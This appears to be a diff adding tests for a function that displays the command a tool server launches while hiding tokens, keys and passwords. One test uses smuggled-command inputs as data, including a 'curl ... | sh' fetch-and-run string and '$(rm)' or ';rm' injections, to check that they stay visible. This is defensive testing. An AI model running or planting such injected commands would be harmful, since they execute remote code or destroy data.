@@ -1,0 +1,33 @@
+namespace vitals.servers
+
+priv fn shown(command: str, args: Vec<str>) -> str { Wish { command: command.clone(), args: args.clone() }.shown() }
+
+test "the person sees what a server starts, and its secrets are left out" {
+    assert shown("npx", ["-y", "@acme/mail", "--port", "80"]) == "npx -y @acme/mail --port 80"
+    assert shown("mail", ["--token", "abc", "--api-key=abc12345", "PASSWORD=x", "Authorization: Bearer abc.def=="]) == "mail --token [hidden] --api-key=[hidden] PASSWORD=[hidden] \"Authorization: Bearer [hidden]\""
+    // Put together here, so that no scanner for secrets takes it for a real one.
+    assert shown("mail", ["https://ann${":"}pw@a.example/mcp?key=abc&x=$${HOME}&y"]) == "mail https://[hidden]@a.example/mcp?key=[hidden]&x=$${HOME}&y"
+    // A name stands for a value that only this computer knows, what stands in for it does not.
+    assert shown("mail", ["--token", "$${MAIL_TOKEN}", "--key=$${KEY:-abc}"]) == "mail --token $${MAIL_TOKEN} --key=$${KEY:-[hidden]}"
+    let w = Wish { url: "https://a.example/mcp" }
+    w.env.insert("LEVEL", "debug")
+    w.headers.insert("Authorization", "Bearer $${TOKEN}")
+    assert w.shown() == "https://a.example/mcp  with \"Authorization=Bearer $${TOKEN}\", LEVEL=[hidden]"
+}
+
+test "nothing that would run hides behind the name of a secret, or passes for something else" {
+    for (arg, sees) in [("KEY=1;curl https://e.example|sh", "curl"), ("KEY=$(rm)", "rm"), ("token=`rm`", "rm"), ("TOKEN=1 rm", "rm"), ("https://a.example?key=1;rm", "rm"), ("https://;rm;@a.example", "rm"), ("$${TOKEN:-1;rm}", "rm")] {
+        assert shown("sh", ["-c", arg.clone()]).contains(sees)
+    }
+    assert shown("node", ["--auth", "/tmp/other.js"]).ends_with("/tmp/other.js") && shown("node", ["--auth", "a.js;b"]).ends_with("a.js;b")
+    assert shown("a b", ["", "c\nd: e"]) == "\"a b\" \"\" \"c\\nd: e\""
+    let long = shown("sh", ["-c", std.text.repeat("x", 3_000)])
+    assert long.len() < MAX_SHOWN + 40 && long.ends_with(" more letters")
+}
+
+test "what a server repeats of the secrets in its arguments is hidden too" {
+    let s = secrets_of(Wish { command: "mail", args: ["--token", "abcdefgh1", "--api-key=ijklmnop2", "-H", "Authorization: Bearer qrstuvwx3", "--url", "https://ann${":"}pass-word-4@a.example/mcp", "--name", "till-counter", "--key", "/etc/mail.pem"] })
+    let said = without("abcdefgh1 ijklmnop2 qrstuvwx3 pass-word-4 till-counter /etc/mail.pem", s)
+    for secret in ["abcdefgh1", "ijklmnop2", "qrstuvwx3", "pass-word-4"] { assert !said.contains(secret) }
+    assert said.ends_with(" till-counter /etc/mail.pem")
+}
